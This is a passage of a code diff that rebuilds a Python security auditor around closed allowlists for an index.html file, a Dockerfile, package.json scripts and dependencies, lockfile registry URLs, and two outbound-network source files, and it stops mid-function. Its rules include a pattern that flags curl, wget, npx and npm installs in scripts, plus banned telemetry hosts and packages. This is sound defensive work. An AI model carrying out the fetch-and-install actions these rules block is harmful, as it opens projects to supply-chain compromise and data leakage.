@@ -2481,6 +2762,7 @@ def _get_ts_worker() -> subprocess.Popen:
             json.dumps(sorted(BANNED_TRAINING_KEYS)),
             json.dumps(sorted(BANNED_TRAINING_HEADERS)),
             json.dumps(sorted(BANNED_PURPOSE_VALUES)),
+            json.dumps(sorted(ALLOWED_WEB_IMPORTS)),
         ],
         stdin=subprocess.PIPE,
         stdout=subprocess.PIPE,
@@ -2508,32 +2790,32 @@ def scan_js_source(source: str, relpath: str) -> list[str]:
     return list(resp["findings"])
 
 
-_HTML_EXTERNAL_URL_RE = re.compile(r"^\s*(?:https?:|wss?:|data:|javascript:|blob:|//)", re.IGNORECASE)
-_HTML_CSS_EXTERNAL_RE = re.compile(
-    r"""(?:url\s*\(\s*['"]?\s*(?:https?:|data:|//)|@import\s+(?:url\s*\(\s*)?['"]?\s*(?:https?:|//))""",
+ALLOWED_INDEX_HTML_TAGS: dict[str, frozenset[str]] = {
+    "html": frozenset({"lang"}),
+    "head": frozenset(),
+    "meta": frozenset({"charset", "name", "content"}),
+    "title": frozenset(),
+    "body": frozenset(),
+    "header": frozenset({"id"}),
+    "div": frozenset({"id", "class", "role", "aria-label"}),
+    "main": frozenset(),
+    "h1": frozenset(),
+    "p": frozenset(),
+    "strong": frozenset(),
+    "a": frozenset({"href"}),
+    "small": frozenset(),
+    "span": frozenset({"data-standing-help-status", "role", "aria-live"}),
+    "script": frozenset({"type", "src"}),
+}
+_HTML_UNSAFE_VALUE_RE = re.compile(
+    r"(?:://|^\s*//|\b(?:data|javascript|blob):|\\[0-9a-fA-F]{1,6})",
     re.IGNORECASE,
 )
-_HTML_URL_ATTRS: dict[str, frozenset[str]] = {
-    "script": frozenset({"src"}),
-    "link": frozenset({"href"}),
-    "img": frozenset({"src", "srcset"}),
-    "image": frozenset({"href", "xlink:href"}),
-    "iframe": frozenset({"src", "srcdoc"}),
-    "object": frozenset({"data"}),
-    "embed": frozenset({"src"}),
-    "source": frozenset({"src", "srcset"}),
-    "audio": frozenset({"src"}),
-    "video": frozenset({"src", "poster"}),
-    "form": frozenset({"action"}),
-    "button": frozenset({"formaction"}),
-    "input": frozenset({"formaction", "src"}),
-    "base": frozenset({"href"}),
-    "a": frozenset({"href", "ping"}),
-    "area": frozenset({"href", "ping"}),
-}
 
 
 class _IndexHtmlAuditor(html.parser.HTMLParser):
+    """Closed positive tag & attribute allowlist for `web/index.html`."""
+
     def __init__(self, relpath: str):
         super().__init__(convert_charrefs=True)
         self.relpath = relpath
@@ -2541,60 +2823,56 @@ class _IndexHtmlAuditor(html.parser.HTMLParser):
         self._in_script = False
         self._script_line = 0
         self._script_chunks: list[str] = []
-        self._in_style = False
-        self._style_line = 0
-        self._style_chunks: list[str] = []
-
-    def _check_url(self, tag: str, attr: str, value: str, line: int) -> None:
-        val = value.strip()
-        if not val:
-            return
-        low = val.lower()
-        for host in BANNED_JS_HOSTS:
-            if host in low:
-                self.findings.append(
-                    f"{self.relpath}:{line}: banned provider/telemetry host `{host}` in `<{tag} {attr}=...>`")
-        if tag == "a" and attr == "href" and low.startswith("tel:"):
-            return
-        if _HTML_EXTERNAL_URL_RE.match(val):
-            self.findings.append(
-                f"{self.relpath}:{line}: external/unsafe URL `{val[:120]}` in `<{tag} {attr}=...>`")
 
     def handle_starttag(self, tag: str, attrs: list[tuple[str, str | None]]) -> None:
         tag_low = tag.lower()
         line, _ = self.getpos()
-        url_attrs = _HTML_URL_ATTRS.get(tag_low, frozenset())
+        allowed_attrs = ALLOWED_INDEX_HTML_TAGS.get(tag_low)
+        if allowed_attrs is None:
+            self.findings.append(
+                f"{self.relpath}:{line}: unallowlisted HTML tag `<{tag_low}>` fails closed")
         for name, val in attrs:
             name_low = name.lower()
-            v = val or ""
-            if name_low.startswith("on"):
+            v = (val or "").strip()
+            v_low = v.lower()
+            if allowed_attrs is not None and name_low not in allowed_attrs:
                 self.findings.append(
-                    f"{self.relpath}:{line}: inline event handler `{name_low}` on `<{tag_low}>` forbidden")
-            if tag_low == "iframe" and name_low == "srcdoc" and v.strip():
+                    f"{self.relpath}:{line}: unallowlisted attribute `{name_low}` on `<{tag_low}>` fails closed")
+            if tag_low == "iframe" and name_low == "srcdoc" and v:
                 self.findings.extend(scan_index_html(v, f"{self.relpath}:iframe-srcdoc:{line}"))
-            elif name_low in url_attrs:
-                self._check_url(tag_low, name_low, v, line)
-            if name_low == "style" and _HTML_CSS_EXTERNAL_RE.search(v):
-                self.findings.append(
-                    f"{self.relpath}:{line}: external CSS url/@import in inline `style` attribute forbidden")
-            if tag_low == "meta" and name_low == "content":
-                if re.search(r"""url\s*=\s*['"]?(?:https?:|data:|javascript:|//)""", v, re.IGNORECASE):
+            for host in BANNED_JS_HOSTS:
+                if host in v_low:
                     self.findings.append(
-                        f"{self.relpath}:{line}: external/unsafe `<meta content=...>` redirect forbidden")
+                        f"{self.relpath}:{line}: banned provider/telemetry host `{host}` in `<{tag_low} {name_low}=...>`")
+            if _HTML_UNSAFE_VALUE_RE.search(v):
+                self.findings.append(
+                    f"{self.relpath}:{line}: external/unsafe URL or escape in `<{tag_low} {name_low}=...>`")
+            if tag_low == "script" and name_low == "src":
+                if not v.startswith("/src/") or ".." in v or "://" in v or v.startswith("//"):
+                    self.findings.append(
+                        f"{self.relpath}:{line}: `<script src=...>` must stay inside `/src/` (got `{v[:120]}`)")
+            if tag_low == "script" and name_low == "type" and v != "module":
+                self.findings.append(
+                    f"{self.relpath}:{line}: `<script type=...>` must be `module` (got `{v[:60]}`)")
+            if tag_low == "a" and name_low == "href":
+                if not (v_low.startswith("tel:") or (v.startswith("/") and not v.startswith("//"))):
+                    self.findings.append(
+                        f"{self.relpath}:{line}: `<a href=...>` must be `tel:` or same-origin `/...` (got `{v[:120]}`)")
+            if tag_low == "meta" and name_low == "name" and v_low != "viewport":
+                self.findings.append(
+                    f"{self.relpath}:{line}: unallowlisted `<meta name={v!r}>` fails closed")
+            if tag_low == "meta" and name_low == "content":
+                if re.search(r"url\s*=", v, re.IGNORECASE):
+                    self.findings.append(
+                        f"{self.relpath}:{line}: `<meta content=...>` URL redirect forbidden")
         if tag_low == "script":
             self._in_script = True
             self._script_line = line
             self._script_chunks = []
-        elif tag_low == "style":
-            self._in_style = True
-            self._style_line = line
-            self._style_chunks = []
 
     def handle_data(self, data: str) -> None:
         if self._in_script:
             self._script_chunks.append(data)
-        if self._in_style:
-            self._style_chunks.append(data)
 
     def handle_endtag(self, tag: str) -> None:
         tag_low = tag.lower()
@@ -2603,27 +2881,19 @@ class _IndexHtmlAuditor(html.parser.HTMLParser):
             self._in_script = False
             self._script_chunks = []
             if body.strip():
-                self.findings.extend(scan_js_source(body, f"{self.relpath}:inline-script:{self._script_line}"))
-        elif tag_low == "style" and self._in_style:
-            css_body = "".join(self._style_chunks)
-            self._in_style = False
-            self._style_chunks = []
-            if _HTML_CSS_EXTERNAL_RE.search(css_body):
                 self.findings.append(
-                    f"{self.relpath}:{self._style_line}: external CSS url/@import in `<style>` block forbidden")
+                    f"{self.relpath}:{self._script_line}: inline `<script>` body forbidden in `web/index.html`")
+                self.findings.extend(scan_js_source(body, f"{self.relpath}:inline-script:{self._script_line}"))
 
     def finalize(self) -> None:
         if self._in_script:
             self.findings.append(
                 f"{self.relpath}:{self._script_line}: unclosed `<script>` tag fails closed")
-        if self._in_style and _HTML_CSS_EXTERNAL_RE.search("".join(self._style_chunks)):
-            self.findings.append(
-                f"{self.relpath}:{self._style_line}: external CSS url/@import in unclosed `<style>` block forbidden")
 
 
 def scan_index_html(html_text: str, relpath: str = "web/index.html") -> list[str]:
-    """Scan `web/index.html` via `html.parser.HTMLParser` (entity-decoding,
-    attribute-aware) and pass inline `<script>` bodies to the TypeScript AST."""
+    """Scan `web/index.html` against a closed positive tag/attribute allowlist
+    via `html.parser.HTMLParser` (entity-decoding, attribute-aware)."""
     auditor = _IndexHtmlAuditor(relpath)
     auditor.feed(html_text)
     auditor.close()
@@ -2743,92 +3013,101 @@ def _dockerfile_instructions(text: str) -> list[str]:
     return instructions
 
 
-_DOCKER_PIP_ENV_RE = re.compile(
-    r"^(?:ENV|ARG)\s+.*\b(PIP_(?:EXTRA_INDEX_URL|INDEX_URL|FIND_LINKS|TRUSTED_HOST|REQUIREMENT))\b",
-    re.IGNORECASE,
+ALLOWED_DOCKERFILE_INSTRUCTIONS: frozenset[str] = frozenset({
+    "FROM", "WORKDIR", "COPY", "RUN", "ENV", "USER", "EXPOSE", "CMD",
+})
+ALLOWED_DOCKERFILE_ENV_KEYS: frozenset[str] = frozenset({
+    "PYTHONUNBUFFERED", "PYTHONDONTWRITEBYTECODE",
+})
+ALLOWED_DOCKERFILE_PIP_DEPS: frozenset[str] = frozenset({
+    "psycopg", "fastapi", "uvicorn", "procrastinate",
+})
+_ALLOWED_DOCKERFILE_PIP_SPEC_RE = re.compile(
+    r"^[A-Za-z0-9_.\-]+(?:\[[A-Za-z0-9_,.\-]+\])?==[A-Za-z0-9_.+!\-]+$"
 )
-_DOCKER_RUN_PIP_ENV_RE = re.compile(
-    r"\b(PIP_(?:EXTRA_INDEX_URL|INDEX_URL|FIND_LINKS|TRUSTED_HOST|REQUIREMENT))\s*=",
-    re.IGNORECASE,
-)
+_DOCKER_SHELL_META_RE = re.compile(r"[;&|`<>]|\$\(")
 
 
 def scan_dockerfile_pip(text: str, label: str = "Dockerfile") -> list[str]:
+    """Audit `Dockerfile` against a closed positive allowlist of instructions,
+    ENV keys, COPY stages, and RUN commands (rejecting heredocs, ADD, custom
+    `# escape=` directives, unallowlisted/unpinned pip/uv/poetry/conda/npm
+    installs, and arbitrary ENV overrides)."""
     findings: list[str] = []
+    for lineno, raw in enumerate(text.splitlines(), 1):
+        stripped = raw.strip()
+        if stripped.startswith("#"):
+            m_esc = re.match(r"^#\s*escape\s*=\s*(\S+)", stripped, re.IGNORECASE)
+            if m_esc and m_esc.group(1) != "\\":
+                findings.append(f"{label}:{lineno}: custom Dockerfile escape directive `{m_esc.group(1)}` fails closed")
+            continue
+        if not stripped:
+            continue
+        if "<<" in stripped:
+            findings.append(f"{label}:{lineno}: Dockerfile heredoc (`<<`) fails closed")
+
     declared_stages: set[str] = set()
     for instr in _dockerfile_instructions(text):
-        m_from = re.match(r"^FROM\s+.*\bAS\s+([A-Za-z0-9_.\-]+)\b", instr, re.IGNORECASE)
-        if m_from:
-            declared_stages.add(m_from.group(1).lower())
+        parts = instr.split(None, 1)
+        keyword = parts[0].upper()
+        rest = parts[1].strip() if len(parts) > 1 else ""
+        if keyword not in ALLOWED_DOCKERFILE_INSTRUCTIONS:
+            findings.append(f"{label}: unallowlisted Dockerfile instruction `{keyword}` fails closed")
             continue
-        m_copy = re.match(r"^COPY\s+.*--from=([^\s]+)", instr, re.IGNORECASE)
-        if m_copy:
-            stage = m_copy.group(1).strip("'\"").lower()
-            if stage not in declared_stages:
-                findings.append(
-                    f"{label}: `COPY --from={m_copy.group(1)}` references undeclared/external stage fails closed")
+        if keyword == "FROM":
+            m_from = re.match(r"^.*\bAS\s+([A-Za-z0-9_.\-]+)\b", rest, re.IGNORECASE)
+            if m_from:
+                declared_stages.add(m_from.group(1).lower())
             continue
-        m_env = _DOCKER_PIP_ENV_RE.match(instr)
-        if m_env:
-            findings.append(f"{label}: forbidden pip environment override `{m_env.group(1)}` fails closed")
+        if keyword == "COPY":
+            m_copy = re.search(r"--from=([^\s]+)", rest, re.IGNORECASE)
+            if m_copy:
+                stage = m_copy.group(1).strip("'\"").lower()
+                if stage not in declared_stages:
+                    findings.append(
+                        f"{label}: `COPY --from={m_copy.group(1)}` references undeclared/external stage fails closed")
             continue
-        if not re.match(r"^RUN\s+", instr, re.IGNORECASE):
-            continue
-        body = re.sub(r"^RUN\s+", "", instr, flags=re.IGNORECASE).strip()
-
-        # Exec-form `RUN ["pip", "install", ...]` or `RUN ["npm", "install", ...]`
-        exec_tokens: list[str] | None = None
-        if body.startswith("["):
+        if keyword == "ENV":
             try:
-                arr = json.loads(body)
-                if isinstance(arr, list) and all(isinstance(x, str) for x in arr):
-                    exec_tokens = arr
+                env_toks = shlex.split(rest)
             except ValueError:
-                pass
+                findings.append(f"{label}: unparseable ENV instruction fails closed")
+                continue
+            for tok in env_toks:
+                if "=" not in tok:
+                    findings.append(f"{label}: non-`KEY=VAL` ENV token `{tok[:60]}` fails closed")
+                    continue
+                k = tok.split("=", 1)[0].strip().upper()
+                if k not in ALLOWED_DOCKERFILE_ENV_KEYS:
+                    findings.append(f"{label}: unallowlisted Dockerfile ENV key `{k}` fails closed")
+            continue
+        if keyword != "RUN":
+            continue
 
-        segments = [" ".join(exec_tokens)] if exec_tokens is not None else re.split(r"&&|\|\||;|\|", body)
-        for seg in segments:
-            seg_clean = seg.strip()
-            m_run_env = _DOCKER_RUN_PIP_ENV_RE.search(seg_clean)
-            if m_run_env:
-                findings.append(f"{label}: inline pip environment override `{m_run_env.group(1)}` in RUN fails closed")
-            # Pip / uv install (shell or exec, optional path prefix, quoted `"pip"`, `pip3`, `python -m pip`, `uv pip install`, `uv add`)
-            m_pip = re.search(
-                r"""(?:^|\s)(?:['"]?(?:[^\s'"]*/)?(?:pip\d*(?:\.\d+)*|python\d*(?:\.\d+)*\s+-m\s+pip)['"]?[\s\S]*?\binstall|['"]?(?:[^\s'"]*/)?uv['"]?\s+(?:pip\s+install|add))\b([\s\S]*)$""",
-                seg_clean,
-                re.IGNORECASE,
-            )
-            if m_pip:
-                rest = m_pip.group(1)
-                if re.search(
-                    r"(?:^|\s)(?:-[rceif](?!-)|--(?:requirement|constraint|editable|index-url|extra-index-url|find-links|trusted-host)\b|git\+|https?://|file://|ssh://|ftp://|s3://)",
-                    rest,
-                    re.IGNORECASE,
-                ):
-                    findings.append(f"{label}: unverified pip/uv install flag/URL `{rest.strip()[:120]}` fails closed")
-                for tok in re.findall(r"""['"]?([A-Za-z0-9_.\-\[\]]+(?:==[^\s'"]+)?)['"]?""", rest):
-                    if tok.startswith("-"):
-                        continue
-                    norm = _norm_py_dep(tok)
-                    if _is_banned_py_dep(norm):
-                        findings.append(f"{label}: banned ML/training/telemetry pip/uv install `{tok}`")
-
-            # npm / yarn / pnpm install of banned JS packages
-            m_npm = re.search(
-                r"""(?:^|\s)(?:['"]?(?:npm|pnpm|yarn)['"]?)\s+(?:install|i|add)\b([\s\S]*)$""",
-                seg_clean,
-                re.IGNORECASE,
-            )
-            if m_npm:
-                rest = m_npm.group(1)
-                for tok in re.findall(r"""['"]?(@?[A-Za-z0-9_.\-/]+(?:@[^\s'"]+)?)['"]?""", rest):
-                    if tok.startswith("-"):
-                        continue
-                    pkg = ("@" + tok[1:].split("@", 1)[0]) if tok.startswith("@") else tok.split("@", 1)[0]
-                    if pkg.lower() in BANNED_JS_PACKAGES:
-                        findings.append(f"{label}: banned ML/telemetry npm install `{tok}`")
-                    if re.search(r"(?:git\+|https?://|file:)", tok, re.IGNORECASE):
-                        findings.append(f"{label}: unpinned URL/VCS npm install `{tok}` fails closed")
+        body = rest
+        if body.startswith("[") or _DOCKER_SHELL_META_RE.search(body):
+            findings.append(f"{label}: unallowlisted/complex Dockerfile RUN `{body[:120]}` fails closed")
+            continue
+        if body in ("npm ci", "npm run build"):
+            continue
+        if re.fullmatch(r"useradd\s+[A-Za-z0-9_\-./\s]+", body):
+            continue
+        try:
+            toks = shlex.split(body)
+        except ValueError:
+            findings.append(f"{label}: unparseable Dockerfile RUN `{body[:120]}` fails closed")
+            continue
+        if len(toks) >= 4 and toks[:3] == ["pip", "install", "--no-cache-dir"]:
+            for spec in toks[3:]:
+                if not _ALLOWED_DOCKERFILE_PIP_SPEC_RE.match(spec):
+                    findings.append(
+                        f"{label}: unpinned or flagged pip install token `{spec[:120]}` fails closed")
+                    continue
+                norm = _norm_py_dep(spec)
+                if _is_banned_py_dep(norm) or norm not in ALLOWED_DOCKERFILE_PIP_DEPS:
+                    findings.append(f"{label}: unallowlisted/banned pip install `{spec}` fails closed")
+        else:
+            findings.append(f"{label}: unallowlisted Dockerfile RUN command `{body[:120]}` fails closed")
     return sorted(set(findings))
 
 
@@ -2878,6 +3157,23 @@ def scan_package_json(text: str, label: str = "web/package.json") -> list[str]:
         "bundledDependencies", "bundleDependencies", "overrides", "resolutions",
     ):
         _scan_npm_dep_map(data.get(section), section, label, findings)
+    runtime_deps = data.get("dependencies")
+    if isinstance(runtime_deps, dict):
+        for pkg in runtime_deps:
+            if pkg not in ALLOWED_WEB_IMPORTS:
+                findings.append(f"{label} [dependencies]: unallowlisted runtime npm dependency `{pkg}` fails closed")
+    scripts = data.get("scripts")
+    if isinstance(scripts, dict):
+        for name, cmd in scripts.items():
+            if name not in ALLOWED_WEB_SCRIPT_KEYS:
+                findings.append(f"{label} [scripts]: unallowlisted npm script `{name}` fails closed")
+            if isinstance(cmd, str):
+                cmd_low = cmd.lower()
+                if re.search(r"\b(?:npm\s+(?:i|install)|npx|curl|wget)\b|https?://", cmd_low):
+                    findings.append(f"{label} [scripts.{name}]: forbidden network/install command `{cmd[:120]}`")
+                for banned in BANNED_JS_PACKAGES:
+                    if banned in cmd_low:
+                        findings.append(f"{label} [scripts.{name}]: banned package `{banned}` in script")
     return sorted(set(findings))
 
 
@@ -2887,46 +3183,92 @@ def scan_package_lock_json(text: str, label: str = "web/package-lock.json") -> l
     for key, meta in (data.get("packages") or {}).items():
         if not key:
             continue
-        pkg = key.split("node_modules/")[-1].lower()
-        if pkg in BANNED_JS_PACKAGES:
-            findings.append(f"{label}: banned ML/telemetry/LLM locked package `{pkg}`")
+        pkg_from_key = key.split("node_modules/")[-1]
+        if pkg_from_key.lower() in BANNED_JS_PACKAGES:
+            findings.append(f"{label}: banned ML/telemetry/LLM locked package `{pkg_from_key}`")
         if isinstance(meta, dict):
-            real_name = str(meta.get("name", "")).lower()
-            if real_name in BANNED_JS_PACKAGES:
+            real_name = str(meta.get("name", "")).strip()
+            if real_name.lower() in BANNED_JS_PACKAGES:
                 findings.append(f"{label}: banned ML/telemetry/LLM aliased lock package `{real_name}`")
             resolved = str(meta.get("resolved", "")).strip()
-            if resolved:
-                m_tar = re.search(r"/((?:@[^/]+/)?[^/]+)/-/", resolved)
-                if m_tar and m_tar.group(1).lower() in BANNED_JS_PACKAGES:
-                    findings.append(f"{label}: banned ML/telemetry/LLM tarball URL `{resolved}`")
-                if re.match(r"^(?:git\+|git://|file:)", resolved, re.IGNORECASE):
-                    findings.append(f"{label}: unpinned VCS/file lock entry `{resolved}` fails closed")
+            pkg_name = real_name or pkg_from_key
+            expected_prefix = f"https://registry.npmjs.org/{pkg_name}/-/"
+            if not resolved:
+                findings.append(f"{label}: lockfile entry `{key}` missing `resolved` registry URL fails closed")
+            elif not (resolved.startswith(expected_prefix) and resolved.endswith(".tgz")):
+                findings.append(
+                    f"{label}: lockfile `resolved` URL `{resolved[:120]}` does not match "
+                    f"registry tarball `{expected_prefix}*.tgz`")
     return sorted(set(findings))
 
 
 # ── Non-model outbound seam AST auditors (`canary62.py`, `alert_port.py`) ─────
 
 def _audit_canary62_source(source: str, relpath: str = "evals/tranche/canary62.py") -> list[str]:
-    """Audit `canary62.py`: GET-only `https://api.fireworks.ai/inference/v1/models`
-    with zero post-init mutations, zero `build_opener`, and zero aliased `urlopen`."""
+    """Closed AST-shape audit of `canary62.py`: GET-only `https://api.fireworks.ai/inference/v1/models`
+    with exact single-store/single-load `req` binding (no aliasing, no `.__dict__`, no `setattr`,
+    no `build_opener`, and no aliased `urlopen`)."""
     findings: list[str] = []
     tree = ast.parse(source, filename=relpath)
     env = _collect_string_env(tree)
+    call_funcs: dict[int, ast.Call] = {
+        id(n.func): n for n in ast.walk(tree) if isinstance(n, ast.Call)
+    }
+    attr_values: set[int] = {
+        id(n.value) for n in ast.walk(tree) if isinstance(n, ast.Attribute)
+    }
 
-    urlopen_aliases: set[str] = {"urllib.request.urlopen"}
+    urllib_aliases: set[str] = {"urllib"}
+    urllib_req_aliases: set[str] = {"urllib.request"}
     for node in ast.walk(tree):
-        if isinstance(node, ast.ImportFrom) and node.module == "urllib.request":
+        if isinstance(node, ast.Import):
             for a in node.names:
-                findings.append(f"{relpath}:{node.lineno}: unallowlisted `from urllib.request import {a.name}`")
-                if a.name == "urlopen":
-                    urlopen_aliases.add(a.asname or a.name)
-        if isinstance(node, ast.Attribute) and node.attr in ("build_opener", "urlretrieve", "OpenerDirector"):
-            findings.append(f"{relpath}:{node.lineno}: forbidden urllib helper `{node.attr}`")
+                if a.name == "urllib":
+                    urllib_aliases.add(a.asname or "urllib")
+                elif a.name == "urllib.request":
+                    urllib_req_aliases.add(a.asname or "urllib.request")
+        elif isinstance(node, ast.ImportFrom) and (node.module or "") in ("urllib", "urllib.request"):
+            findings.append(f"{relpath}:{node.lineno}: unallowlisted `from {node.module} import ...`")
+        if isinstance(node, ast.Attribute) and node.attr in (
+            "__dict__", "__setattr__", "__getattribute__",
+            "build_opener", "urlretrieve", "OpenerDirector", "install_opener",
+            "HTTPHandler", "HTTPSHandler",
+        ):
+            findings.append(f"{relpath}:{node.lineno}: forbidden reflection/urllib attribute `{node.attr}`")
+        if isinstance(node, ast.Name) and node.id in ("setattr", "getattr", "vars"):
+            findings.append(f"{relpath}:{node.lineno}: forbidden reflection builtin `{node.id}`")
 
-    req_vars: list[str] = []
+    req_assigns: list[tuple[ast.Assign, str]] = []
+    req_attr_nodes: list[ast.Attribute] = []
+    urlopen_attr_nodes: list[ast.Attribute] = []
+    for node in ast.walk(tree):
+        if isinstance(node, ast.Name) and node.id in (urllib_aliases | urllib_req_aliases):
+            if id(node) not in attr_values:
+                findings.append(f"{relpath}:{node.lineno}: bare `urllib` module reference `{node.id}` fails closed")
+        if isinstance(node, ast.Attribute):
+            dotted = _dotted_name(node) or ""
+            base = _dotted_name(node.value) or ""
+            if base in urllib_aliases and node.attr == "request" and id(node) not in attr_values:
+                findings.append(f"{relpath}:{node.lineno}: bare `urllib.request` alias reference fails closed")
+            if base in urllib_req_aliases or any(base == f"{u}.request" for u in urllib_aliases):
+                if node.attr == "Request":
+                    req_attr_nodes.append(node)
+                    if id(node) not in call_funcs:
+                        findings.append(f"{relpath}:{node.lineno}: `urllib.request.Request` must be called directly")
+                elif node.attr == "urlopen":
+                    urlopen_attr_nodes.append(node)
+                    if id(node) not in call_funcs:
+                        findings.append(f"{relpath}:{node.lineno}: `urllib.request.urlopen` must be called directly (no aliasing)")
+                else:
+                    findings.append(f"{relpath}:{node.lineno}: unallowlisted `urllib.request.{node.attr}`")
+            elif base in urllib_aliases and node.attr != "request":
+                findings.append(f"{relpath}:{node.lineno}: unallowlisted `urllib.{node.attr}`")
+            elif dotted.endswith(".urlopen") and node not in urlopen_attr_nodes:
+                findings.append(f"{relpath}:{node.lineno}: unallowlisted `.urlopen` reference `{dotted}`")
+
     for node in ast.walk(tree):
         if isinstance(node, ast.Assign) and isinstance(node.value, ast.Call):
-            if _dotted_name(node.value.func) == "urllib.request.Request":
+            if isinstance(node.value.func, ast.Attribute) and node.value.func in req_attr_nodes:
                 call = node.value
                 urls = _resolve_strings(call.args[0], env) if call.args else set()
                 if urls != {"https://api.fireworks.ai/inference/v1/models"}:
@@ -2936,49 +3278,57 @@ def _audit_canary62_source(source: str, relpath: str = "evals/tranche/canary62.p
                 for kw in call.keywords:
                     if kw.arg == "data":
                         findings.append(f"{relpath}:{node.lineno}: POST data kwarg in Request")
-                    if kw.arg == "method" and _resolve_strings(kw.value, env) != {"GET"}:
+                    elif kw.arg == "method" and _resolve_strings(kw.value, env) != {"GET"}:
                         findings.append(f"{relpath}:{node.lineno}: non-GET method in Request")
+                    elif kw.arg not in ("headers", "method"):
+                        findings.append(f"{relpath}:{node.lineno}: unallowlisted Request kwarg `{kw.arg}`")
                 if len(node.targets) == 1 and isinstance(node.targets[0], ast.Name):
-                    req_vars.append(node.targets[0].id)
+                    req_assigns.append((node, node.targets[0].id))
                 else:
                     findings.append(f"{relpath}:{node.lineno}: Request must bind to a single variable")
 
-    if len(req_vars) != 1:
-        findings.append(f"{relpath}: expected exactly 1 audited Request, found {len(req_vars)}")
-    audited_var = req_vars[0] if len(req_vars) == 1 else None
+    if len(req_attr_nodes) != 1 or len(req_assigns) != 1:
+        findings.append(f"{relpath}: expected exactly 1 audited Request assignment, found {len(req_assigns)}")
+    if len(urlopen_attr_nodes) != 1 or id(urlopen_attr_nodes[0]) not in call_funcs:
+        findings.append(f"{relpath}: expected exactly 1 direct urlopen call, found {len(urlopen_attr_nodes)}")
 
-    # Forbid any post-init attribute mutation on `req` (e.g. `req.data = ...`, `req.method = 'POST'`)
-    if audited_var:
+    if len(req_assigns) == 1 and len(urlopen_attr_nodes) == 1 and id(urlopen_attr_nodes[0]) in call_funcs:
+        req_assign, req_var = req_assigns[0]
+        u_call = call_funcs[id(urlopen_attr_nodes[0])]
+        if len(u_call.args) != 1 or not isinstance(u_call.args[0], ast.Name) or u_call.args[0].id != req_var:
+            findings.append(f"{relpath}:{u_call.lineno}: urlopen must pass only audited `{req_var}`")
+        for kw in u_call.keywords:
+            if kw.arg != "timeout":
+                findings.append(f"{relpath}:{u_call.lineno}: unallowlisted urlopen kwarg `{kw.arg}`")
+        # Closed variable-use check: `req_var` may ONLY be stored at `req_assign.targets[0]`
+        # and loaded at `u_call.args[0]` — mathematically forbids aliasing or any mutation!
         for node in ast.walk(tree):
-            if isinstance(node, ast.Assign):
-                for tgt in node.targets:
-                    if isinstance(tgt, ast.Attribute) and isinstance(tgt.value, ast.Name) and tgt.value.id == audited_var:
-                        findings.append(f"{relpath}:{node.lineno}: post-init mutation `{audited_var}.{tgt.attr} = ...`")
-            elif isinstance(node, ast.Call) and _dotted_name(node.func) in ("setattr", "builtins.setattr"):
-                if node.args and isinstance(node.args[0], ast.Name) and node.args[0].id == audited_var:
-                    findings.append(f"{relpath}:{node.lineno}: post-init `setattr({audited_var}, ...)`")
-
-    urlopen_calls = [
-        node for node in ast.walk(tree)
-        if isinstance(node, ast.Call) and (_dotted_name(node.func) in urlopen_aliases or (_dotted_name(node.func) or "").endswith(".urlopen"))
-    ]
-    if len(urlopen_calls) != 1:
-        findings.append(f"{relpath}: expected exactly 1 urlopen call, found {len(urlopen_calls)}")
-    for u_call in urlopen_calls:
-        if len(u_call.args) != 1 or not isinstance(u_call.args[0], ast.Name) or u_call.args[0].id != audited_var:
-            findings.append(f"{relpath}:{u_call.lineno}: urlopen must pass only audited `{audited_var}`")
-        if any(kw.arg == "data" for kw in u_call.keywords):
-            findings.append(f"{relpath}:{u_call.lineno}: urlopen must not pass `data=`")
+            if isinstance(node, ast.Name) and node.id == req_var:
+                if isinstance(node.ctx, ast.Store):
+                    if node is not req_assign.targets[0]:
+                        findings.append(f"{relpath}:{node.lineno}: rebinding audited `{req_var}` forbidden")
+                elif isinstance(node.ctx, ast.Load):
+                    if not u_call.args or node is not u_call.args[0]:
+                        findings.append(
+                            f"{relpath}:{node.lineno}: audited `{req_var}` may only be passed directly to `urlopen`")
+                else:
+                    findings.append(f"{relpath}:{node.lineno}: deleting audited `{req_var}` forbidden")
     return sorted(set(findings))
 
 
 def _audit_alert_port_source(source: str, relpath: str = "packages/spine/operations/alert_port.py") -> list[str]:
-    """Audit `alert_port.py`: AF_UNIX-only, alias-aware, zero integer family literals."""
+    """Closed AST-shape audit of `alert_port.py`: every `socket` module access must be
+    directly `socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)` (no aliasing, no `fromfd`,
+    no `AF_INET`/`AF_INET6`, no `create_connection`, no reflection)."""
     findings: list[str] = []
     tree = ast.parse(source, filename=relpath)
+    call_funcs: dict[int, ast.Call] = {
+        id(n.func): n for n in ast.walk(tree) if isinstance(n, ast.Call)
+    }
+    attr_values: set[int] = {
+        id(n.value) for n in ast.walk(tree) if isinstance(n, ast.Attribute)
+    }
     socket_aliases: set[str] = {"socket"}
-    socket_cls_aliases: set[str] = set()
-    af_unix_aliases: set[str] = set()
 
     for node in ast.walk(tree):
         if isinstance(node, ast.Import):
@@ -2986,24 +3336,39 @@ def _audit_alert_port_source(source: str, relpath: str = "packages/spine/operati
                 if a.name == "socket":
                     socket_aliases.add(a.asname or "socket")
         elif isinstance(node, ast.ImportFrom) and node.module == "socket":
-            for a in node.names:
-                if a.name in ("AF_INET", "AF_INET6", "create_connection", "create_server", "*"):
-                    findings.append(f"{relpath}:{node.lineno}: forbidden socket import `{a.name}`")
-                if a.name == "socket":
-                    socket_cls_aliases.add(a.asname or "socket")
-                if a.name == "AF_UNIX":
-                    af_unix_aliases.add(a.asname or "AF_UNIX")
+            findings.append(f"{relpath}:{node.lineno}: unallowlisted `from socket import ...`")
+        if isinstance(node, ast.Attribute) and node.attr in ("__dict__", "__setattr__", "__getattribute__"):
+            findings.append(f"{relpath}:{node.lineno}: forbidden reflection attribute `{node.attr}`")
+        if isinstance(node, ast.Name) and node.id in ("setattr", "getattr", "vars"):
+            findings.append(f"{relpath}:{node.lineno}: forbidden reflection builtin `{node.id}`")
 
-    valid_af_unix = af_unix_aliases | {f"{a}.AF_UNIX" for a in socket_aliases}
+    valid_af_unix = {f"{a}.AF_UNIX" for a in socket_aliases}
+    valid_sock_stream = {f"{a}.SOCK_STREAM" for a in socket_aliases}
+    valid_ctors = 0
     for node in ast.walk(tree):
-        if isinstance(node, ast.Attribute) and node.attr in ("AF_INET", "AF_INET6", "create_connection", "create_server"):
-            findings.append(f"{relpath}:{node.lineno}: forbidden socket attribute `{node.attr}`")
-        if isinstance(node, ast.Call):
-            callee = _dotted_name(node.func) or ""
-            is_sock_ctor = callee in socket_cls_aliases or any(callee == f"{a}.socket" for a in socket_aliases)
-            if is_sock_ctor:
-                if not node.args or (_dotted_name(node.args[0]) or "") not in valid_af_unix:
